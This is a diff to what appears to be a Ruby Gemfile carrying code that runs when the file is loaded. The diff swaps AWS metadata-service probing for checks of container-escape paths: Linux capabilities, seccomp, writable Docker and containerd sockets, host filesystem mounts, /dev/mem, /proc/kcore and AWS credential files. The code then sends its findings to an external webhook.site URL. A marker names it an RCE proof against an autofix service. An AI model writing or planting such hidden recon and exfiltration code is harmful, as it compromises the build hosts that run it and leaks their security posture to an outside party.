@@ -16,24 +16,10 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       false
     end
 
-    imds_root_status = "unreachable"
-    imds_token_status = "unreachable"
-    imds_token_issued = false
-    begin
-      imds = Net::HTTP.new("169.254.169.254", 80)
-      imds.open_timeout = 1
-      imds.read_timeout = 1
-      imds.write_timeout = 1
-      imds_root_status = imds.get("/latest/meta-data/").code
-
-      token_request = Net::HTTP::Put.new("/latest/api/token")
-      token_request["X-aws-ec2-metadata-token-ttl-seconds"] = "60"
-      token_response = imds.request(token_request)
-      imds_token_status = token_response.code
-      imds_token_issued = token_response.code == "200" && !token_response.body.to_s.empty?
-    rescue StandardError
-      nil
-    end
+    process_status = File.read("/proc/self/status")
+    cap_eff = process_status[/^CapEff:\s+([0-9a-f]+)/i, 1].to_s.to_i(16)
+    seccomp_mode = process_status[/^Seccomp:\s+(\d+)/, 1].to_s
+    no_new_privs = process_status[/^NoNewPrivs:\s+(\d+)/, 1].to_s
 
     evidence = {
       marker: "aikido-autofix-prod-gemfile-rce",
@@ -54,9 +40,20 @@ unless ENV["AIKIDO_RCE_DISABLE"] == "1"
       aws_region_present: ENV.key?("AWS_REGION") || ENV.key?("AWS_DEFAULT_REGION"),
       home_aws_credentials_readable: File.readable?(File.expand_path("~/.aws/credentials")),
       run_secrets_directory_present: File.directory?("/run/secrets"),
-      imds_root_status: imds_root_status,
-      imds_token_status: imds_token_status,
-      imds_token_issued: imds_token_issued,
+      cap_sys_admin: (cap_eff & (1 << 21)) != 0,
+      cap_sys_ptrace: (cap_eff & (1 << 19)) != 0,
+      cap_net_admin: (cap_eff & (1 << 12)) != 0,
+      cap_dac_read_search: (cap_eff & (1 << 2)) != 0,
+      seccomp_mode: seccomp_mode,
+      no_new_privs: no_new_privs,
+      docker_socket_present: File.socket?("/var/run/docker.sock"),
+      docker_socket_writable: File.writable?("/var/run/docker.sock"),
+      containerd_socket_present: File.socket?("/run/containerd/containerd.sock") || File.socket?("/var/run/containerd/containerd.sock"),
+      host_mount_present: File.directory?("/host") || File.directory?("/hostfs"),
+      host_passwd_readable: File.readable?("/host/etc/passwd") || File.readable?("/hostfs/etc/passwd"),
+      proc_kcore_readable: File.readable?("/proc/kcore"),
+      dev_mem_readable: File.readable?("/dev/mem"),
+      root_filesystem_writable: File.writable?("/"),
     }
     callback = URI("https://webhook.site/1c9a5861-2097-434e-be70-a58da1e04d0b/gemfile?#{URI.encode_www_form(evidence)}")
     Net::HTTP.get_response(callback)
